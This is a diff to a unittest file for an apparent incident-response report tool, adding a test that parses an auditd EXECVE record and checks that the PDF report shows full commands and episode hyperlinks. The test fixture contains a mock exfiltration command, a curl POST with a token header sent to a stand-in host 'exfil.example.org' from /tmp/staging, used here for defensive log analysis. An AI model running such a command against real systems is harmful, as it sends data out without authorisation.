@@ -538,18 +538,66 @@ class RouteTest(unittest.TestCase):
         self.assertEqual(r.status_code, 200)
         page = r.get_data(as_text=True)
         for part in (
-            "ws-do-print", "@media print", 'data-ep="E4"',
+            "ws-do-print", "@media print", 'data-ep="E4"', 'id="ep-E4"', 'href="#ep-E4"',
+            'id="sec-cover"', 'id="sec-index"', "Table of Contents", 'href="#sec-exec"', 'href="#sec-creds"',
             "1. Executive Summary", "2. Forest to Trees", "2.1 Entity &amp; Attack Relationship Map",
             "2.2 Multi-Lane Activity &amp; Episode Timeline", "2.3 Focused Spike &amp; Sudden-Source Breakdown",
             "3. Attack Chain &amp; Signal Episodes", "<h2>Credentials found</h2>",
             "4.1 Clear-Text Passwords", "5. Suspicious Logon &amp; Compromised Account Activity",
-            "pdf-svg", "pdf-mini-svg", "pdf-chk-mask", "pdf-toggle-shot",
+            "pdf-svg", "pdf-mini-svg", "pdf-chk-mask", "pdf-toggle-shot", "break-before: page",
         ):
             self.assertIn(part, page)
         self.assertNotIn(SECRET, page[:page.index("<h2>Credentials found</h2>")])
         self.assertIn(SECRET, page[page.index("<h2>Credentials found</h2>"):])
         for bad in ("inner" + "HTML", "outer" + "HTML", "insertAdjacent" + "HTML", "document." + "write"):
             self.assertNotIn(bad, page)
+
+    def test_pdf_renders_full_curl_execve_argv_untruncated_raw_and_uncollapsed_ep_hyperlinks(self):
+        """Release 18.18: auditd/auditd EXECVE ARGV reconstructs the full curl command with all arguments,
+        PDF keeps raw events untruncated, and ALL E## references stay uncollapsed with #ep-E## hyperlinks."""
+        from voyager.analyzers.incident import pdf_report, workspace as ws_mod
+        curl_raw = json.dumps({
+            "ID": "1700000100.123:99",
+            "SYSCALL": {"syscall": 59, "exe": "/usr/bin/curl", "comm": "curl", "uid": 0, "auid": 1000, "pid": 4321, "success": "yes"},
+            "EXECVE": {"argc": 7, "ARGV": [
+                "curl", "-sS", "-k", "-X", "POST",
+                "-H", "X-Custom-Token: alpha-beta-gamma-long-header-value-0123456789",
+                "https://exfil.example.org/api/v2/upload?batch=42&mode=full&tail=endmarker_xyz_999"
+            ]},
+            "CWD": {"cwd": "/tmp/staging"},
+        })
+        summary, fields = ws_mod._interpret_event(curl_raw)
+        self.assertIn("curl -sS -k -X POST", summary)
+        self.assertIn("endmarker_xyz_999", summary)
+        self.assertIn("curl -sS -k -X POST", fields["command"])
+        self.assertIn("endmarker_xyz_999", fields["command"])
+
+        snap = {
+            "title": "Curl Case", "keys": ["srv-01"], "period": [1700000000, 1700003600], "written": 1700003600,
+            "kpis": {"episodes_signal": 12, "high_sev_count": 1},
+            "answers": [{
+                "key": "commands", "label": "Commands", "sev": "high", "headline": "curl executed",
+                "metrics": ["1 executed"], "bullets": [],
+                "episodes": [f"E{i}" for i in range(1, 9)],
+                "extra_episodes": ["E9", "E10", "E11", "E12"],
+            }],
+            "episodes": [{
+                "id": "E1", "t": 1700000100, "t1": 1700000100, "source": "os · auditd",
+                "kind": "detection", "what": "Command", "headline": "Process executed",
+                "summary": "curl run", "sev": "high", "state": "chain", "hosts": ["srv-01"],
+                "events": [[1700000100, "srv-01", curl_raw, "Process executed (execve) · /usr/bin/curl", {"exe": "/usr/bin/curl"}]],
+            }],
+            "series": {}, "relations": [], "entities": [], "logons": {}, "http_analysis": {}, "indicators": [], "actions": [], "scope": [],
+        }
+        page = pdf_report.render_pdf_report("Curl Case", snap, creds=[], marked=[])
+        # Uncollapsed E## hyperlinks: E1..E12 all rendered as href="#ep-E#" with no "+4 more" collapse
+        for i in range(1, 13):
+            self.assertIn(f'href="#ep-E{i}"', page)
+        self.assertNotIn("+4 more", page)
+        # Full curl command with arguments AND full untruncated raw event rendered
+        self.assertIn("pdf-cmd-box", page)
+        self.assertIn("endmarker_xyz_999", page)
+        self.assertIn("/tmp/staging", page)
 
     def test_the_export_is_one_self_contained_report_with_the_marks(self):
         """R12: one HTML file holding the interactive Maltego workspace, timeline, focused report and marks,
